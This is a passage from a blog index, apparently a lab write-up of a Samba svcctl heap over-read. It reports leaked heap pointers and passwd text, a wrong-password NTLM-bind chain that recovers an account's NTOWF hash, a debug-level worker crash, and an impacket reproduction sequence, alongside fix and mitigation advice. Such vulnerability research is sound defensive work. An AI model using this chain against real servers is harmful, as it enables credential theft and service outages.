-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">iter 0   nz 1933   utf16 132</span><br><span class="line">iter 1   nz 1930   utf16 132</span><br><span class="line">iter 2   nz 1950   utf16 132</span><br><span class="line">...</span><br><span class="line">iter 11  nz 1219   utf16 132</span><br></pre></td></tr></table></figure>
-<p>12 次里有 12 次，B 的服务名都躺在 A 的回包 offset 132 上（UTF-16LE）。换一轮、换 worker 位置会漂（见过一次是从第 4 次泄露起出现在 4770，还是 ASCII 形态），说明这块窗口是  <code>p-&gt;mem_ctx</code>  这个 talloc pool 被上一个请求复用后的残片，而不是随机地址。这也解释了下面那件事为什么会翻车。</p>
-<p>顺带一提，这一个 8192 字节回包里数到 107 个 8 字节对齐的指针：0x55/0x56/0x57 开头的指向堆，0x7f 开头的指向 libndr 那些库，ASLR 一圈都不用绕；还有整段  <code>/etc/passwd</code>  文本，因为 getpwnam 的缓冲也在这堆里。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976770314-3s01g-blog_4hao_fig4_leak_contents.png?v=2" alt="一个 8192 字节回包里能读到什么" /></p>
-<h3 id="二-条件性负样本只钉一个-assoc_group-的-75-条-0-命中"><a class="anchor" href="#二-条件性负样本只钉一个-assoc_group-的-75-条-0-命中">#</a> 二、条件性负样本：只钉一个 assoc_group 的 75 条 0 命中</h3>
-<p>公开 PoC 里最 dirty 的一招是 &quot;先拿错误口令对目标账号做一次 NTLM RPC bind（口令错不要紧，认证路径会把账号的 NTOWF 读进 worker 的堆），然后对泄露结果做 diff&quot;。我照这个思路试了一遍：先算出 u1 的 NTOWF（取前 4 字节  <code>0xdc901b4d</code>  做精确比对，其余略），钉在同一个 assoc_group 上做了 25 次错误口令的 NTLM bind，每次之后打 3 条泄露 ——75 条里一次都没捞到那 16 字节。</p>
-<p>但这是个条件性负样本，不能读成 &quot;链不成立&quot;：25 次 prime 和紧随的 3 条泄露全在同一个 assoc_group 里，等于只盯着一个 rpcd_classic worker 的堆，采样窗口就只有那么几条连接。后续把采样扩成跨 worker 的轮询就复现了：3 条连接分别被 assoc_group 钉到 3 个不同的 rpcd_classic worker，对它们轮询，第 0~3 轮就拿到了 NTOWF，三次偏移分别是 2099、5651、7299。</p>
-<p>所以 &quot;错口令 NTLM bind → NTOWF 进 worker 堆 → 同 worker 的 svcctl over-read 把它读出来&quot; 这条链在 4.22.11 上是成立的。在 Debian 13 上跟着测的朋友如果 0 命中，先确认你的泄露连接有没有和 prime 落进同一个 worker，别把采样假阴性写成 &quot;已修复&quot;。</p>
-<p>顺手把另外两条路也堵死了，一并记下来：</p>
-<ul>
-<li><code>info_level</code>  传 1 / 2 / 0xffffffff：服务端返回  <code>WERR_INVALID_LEVEL</code> （0x7c），8192 字节回包全是零 ——stub 那边本来就是 talloc_zero 出来的，没有第二条变体。</li>
-<li>想捞别人的 session_key：试了客户端 u2 走 NTLM bind 之后搜它的 16 字节 session key（ <code>57676b76536b453873345353306d7377</code> ），30 条泄露 0 命中；而且挂上 u2 之后第一条泄露的非零字节从 4000+ 掉到 37，认证路径会重置这块 pool，想捞得挑别的时间窗。</li>
-</ul>
-<h3 id="三-高-debug-level-下一个包把-worker-打死sigsegv-in-ndr_print_array_uint8"><a class="anchor" href="#三-高-debug-level-下一个包把-worker-打死sigsegv-in-ndr_print_array_uint8">#</a> 三、高 debug level 下，一个包把 worker 打死（SIGSEGV in ndr_print_array_uint8）</h3>
-<p>这条是意外。我把  <code>smb.conf</code>  的 log level 开到 10 排查别的东西，接着打了十几次 8192 的请求，然后 rpcd_classic 挂了一个：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rpcd_classic[739535]: INTERNAL ERROR: Signal 11: Segmentation fault in rpcd_classic pid 739535 (4.22.11-Debian-4.22.11+dfsg-0+deb13u1)</span><br><span class="line">BACKTRACE: 24 stack frames</span><br><span class="line">  #4 libndr.so.6(ndr_print_array_uint8+0xb2)</span><br><span class="line">  #5 libndr-standard.so.0(ndr_print_svcctl_QueryServiceStatusEx+0x12d)</span><br><span class="line">  #6 libndr.so.6(ndr_print_function_debug+0x68)</span><br><span class="line">  #7 rpcd_classic(svcctl__op_reply+0x2e10)</span><br></pre></td></tr></table></figure>
-<p>原因是服务端 stub 在序列化回包前，会按 debug 级别用  <code>ndr_print_*</code>  把整个 out 结构打一遍；它照  <code>needed</code> （8192）去走那个 36 字节的 blob，走到底踩进没映射的页。我回头用 log level 0/1/2/3 各打了 5 发 8192 的泄露，都没崩 —— 所以这是 &quot;开了高 debug 的机器&quot; 才有的额外暴击，而且一次 SIGSEGV 会把同一个 worker 上所有客户端的连接一起带走。对外服务的 samba 别长期挂着 log level 10 排障就对了。</p>
-<h2 id="怎么修-怎么查"><a class="anchor" href="#怎么修-怎么查">#</a> 怎么修、怎么查</h2>
-<p>修复版本：Samba 4.25.4 / 4.24.11 / 4.23.15，Debian 已经回移到 4.22.11+dfsg-0+deb13u3（我们实测该版本全矩阵 0 泄露）。补丁做的事情： <code>buffer_size = blob.length</code> ，补  <code>blob.length &gt; r-&gt;in.offered</code>  的边界检查，再把 blob  <code>memcpy</code>  进 stub 分配好的 8192 字节缓冲里，顺带把  <code>svc_stat_proc = &#123;&#125;</code>  的初始化也补了。</p>
-<div class="note warning">
-<p><strong>缓解与自查</strong></p>
-<ul>
-<li>不能立刻升级的话， <code>restrict anonymous = 2</code>  能断掉匿名这条路（匿名打印 / 匿名共享会一起受影响），advisory 也是这么建议的。</li>
-<li>自查别只发 offered=36 的请求，那玩意儿在漏洞版上也返回全零；至少看到 offered=40 出现非零才算数。比较稳的办法是打 8192 看尾部非零字节。</li>
-<li>默认 log level 下这几条匿名 svcctl 请求不留什么痕迹（我们 log level 0~3 全程无感），要审计得自己上 full_audit 或者抓 IPC$ 的匿名会话。</li>
-</ul>
-</div>
-<div class="note info">
-<p><strong>复现清单</strong></p>
-<ol>
-<li>一台 Debian 13 VM，装 samba 4.22.11+dfsg-0+deb13u1（先关掉系统 smbd/nmbd/winbind）。</li>
-<li><code>ip netns add sambalab</code>  把 smbd 关进 netns，只留  <code>interfaces = lo</code>  +  <code>bind interfaces only = yes</code> ，别碰真网卡。</li>
-<li>smb.conf 里  <code>security = user</code> 、 <code>map to guest = bad user</code> 、 <code>restrict anonymous = 0</code> 、 <code>load printers = no</code> 。</li>
-<li>起 smbd 前记得  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> （见下面踩坑第一条）。</li>
-<li>impacket venv 里：匿名连  <code>\pipe\svcctl</code>  →  <code>hROpenSCManagerW(dwDesiredAccess=SC_MANAGER_CONNECT)</code>  →  <code>hROpenServiceW(&quot;Spooler&quot;, SERVICE_QUERY_STATUS)</code>  →  <code>RQueryServiceStatusEx(info_level=0, cbBufSize=8192)</code> ，然后直接拆 4 字节 NDR 长度 + 缓冲。</li>
-</ol>
-</div>
-<h2 id="踩过的三个坑"><a class="anchor" href="#踩过的三个坑">#</a> 踩过的三个坑</h2>
-<p><strong>坑一：匿名开 IPC$ 一直是 STATUS_ACCESS_DENIED。</strong> 日志里  <code>Successful AuthZ: [SMB2,NTLMSSP] user [NT AUTHORITY]\[ANONYMOUS LOGON] [S-1-5-7]</code>  之后照样被拒（0xc0000022）。翻了 samba 的  <code>loadparm.c</code>  才知道  <code>lp_add_ipc()</code>  把 IPC$ 这个 share 的 path 设成了  <code>tmpdir()</code> ；而我 shell 里的 TMPDIR 指向一个 nobody (65534) 进不去的目录， <code>vfs_ChDir</code>  失败就把整个连接拒了。启动 smbd 前  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> ，问题消失。</p>
-<p><strong>坑二： <code>/usr/libexec/samba/samba-dcerpcd</code>  和 smbd 里编译死的  <code>/usr/lib/x86_64-linux-gnu/samba</code>  对不上。</strong> dcerpcd 起不来的时候，所有管道访问还是 access denied，看着像权限问题，其实是找不到 helper。我手工做了几个软链接才把 dcerpcd 和 5 个 rpcd_classic 拉起来。</p>
-<p><strong>坑三：impacket 的  <code>dce.bind()</code>  在口令错误时不抛异常。</strong> 它发完最后一轮 NTLM 报文就 return，服务端的 bind_nak 根本没读，屏幕上会打印 &quot;BIND SUCCEEDED (unexpected!)&quot;—— 其实认证早就失败了，别被它骗。</p>
-<p>参考：Samba 安全公告 CVE-2026-125632、Samba bug #16247、Debian 安全跟踪页（samba 4.22.11+dfsg-0+deb13u3 changelog）、公开 PoC 仓库 Dannners/CVE-2026-125632_POC。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>Samba</tag>
-        <tag>CVE-2026-125632</tag>
-        <tag>堆越界读</tag>
-        <tag>DCE/RPC</tag>
       </tags>
   </entry>
 </search>
